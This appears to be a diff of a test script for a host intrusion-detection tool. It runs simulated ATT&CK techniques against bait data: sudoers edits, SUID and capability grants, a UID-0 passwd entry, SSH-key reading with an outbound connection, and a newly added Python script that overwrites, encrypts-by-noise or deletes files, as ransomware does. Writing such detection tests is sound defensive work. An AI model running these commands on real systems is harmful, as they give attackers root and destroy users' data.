@@ -182,6 +182,8 @@ try "SUID program that waits [T1548.001]" 'bench-waits' "root 'install -m4755 $t
 try "SUID program that a package brought without it [T1195.002]" '/bin/find([^a-z.]|$)' "root 'chmod u+s \$(readlink -f \$(command -v find))' && find /dev/null"
 try "program that may become root (capability) [T1548.001]" 'bench-cap' "root 'install -m755 $true /usr/local/bin/bench-cap; setcap cap_setuid+ep /usr/local/bin/bench-cap' ; /usr/local/bin/bench-cap; true"
 try "sudo rule [T1548.003]" 'sudoers|[Ss]udo rule' "root 'echo \"nobody ALL=(ALL) NOPASSWD: /usr/bin/true\" >/etc/sudoers.d/bench; chmod 440 /etc/sudoers.d/bench'"
+try "sudo rule added to a file that is there [T1548.003]" 'sudoers[.]d/bench-old' "root 'echo \"# bench\" >>/etc/sudoers.d/bench-old'"
+try "sudo rule put in the place of another [T1548.003]" 'sudoers[.]d/bench-swap' "root 'echo \"# new\" >/etc/sudoers.d/.x; chmod 440 /etc/sudoers.d/.x; mv /etc/sudoers.d/.x /etc/sudoers.d/bench-swap'"
 try "second account with root's number [T1136.001]" 'benchroot' "root 'echo \"benchroot:x:0:0::/root:/bin/sh\" >>/etc/passwd'"
 try "user in a group like root [T1098.007]" 'docker' "root 'groupadd docker 2>/dev/null || addgroup docker 2>/dev/null; usermod -aG docker sam || addgroup sam docker'"
 try "service file that everyone can change [T1543.002]" 'Weak spots.*(bench-root|can change|write)' "root 'chmod 666 /etc/systemd/system/bench-root.service || chmod 666 /etc/init.d/bench-root'"
@@ -255,6 +257,27 @@ try "script reads two kinds of keys [T1552.001]" 'sweep[.]py read SSH keys.*clou
 try "keys read and then sent [T1041]" 'send[.]py read SSH keys.*talks to' "printf 'import os, socket, time\nk = open(os.path.expanduser(\"~/.ssh/id_ed25519\"), \"rb\").read()\ntry: socket.create_connection((\"$far\", 8000), 3).send(b\"x\")\nexcept OSError: pass\ntime.sleep(12)\n' >~/work/send.py && systemd-run --user --wait -q python3 /home/sam/work/send.py"
 try "bait file read [T1552.001]" 'a fake key' "cat ~/.ssh/id_rsa.old >/dev/null; sleep 3"
 try "npm: install script that reads keys [T1195.001]" 'started by npm.*read|read SSH keys.*cloud keys' "npm_config_dangerously_allow_all_scripts=true npm_project reads-keys 'node setup.js' 'const fs = require(\"fs\"); for (const f of [\".ssh/id_ed25519\", \".aws/credentials\"]) fs.readFileSync(process.env.HOME + \"/\" + f);'"
+
+# --- Many files at once. They hold nothing but made-up notes. What is paused waits for an answer that
+# nobody gives here, so it is ended. ---
+
+old_files ~/letters ~/photos ~/taxes
+cat >~/work/over.py <<'P'
+import os, sys, glob, time
+way, top = sys.argv[1:]
+for f in glob.glob(top + "/*/*.txt"):
+    size = os.path.getsize(f)
+    if way == "over": open(f, "r+b").write(os.urandom(size))
+    elif way == "swap": open(f + ".locked", "wb").write(os.urandom(size)); os.remove(f)
+    else: os.remove(f)
+    time.sleep(0.002)
+P
+for n in swap wipe; do cp ~/work/over.py ~/work/$n.py; done
+try "files overwritten with noise [T1486]" 'letters, as ransomware' "timeout -s KILL 8 python3 ~/work/over.py over ~/letters; true"
+sleep 2
+try "files swapped for noise [T1486]" 'photos, as ransomware' "timeout -s KILL 8 python3 ~/work/swap.py swap ~/photos; true"
+sleep 2
+try "files deleted by a script [T1485]" 'deleted .*taxes' "timeout -s KILL 8 python3 ~/work/wipe.py wipe ~/taxes; true"
 
 settle "$patience"
 
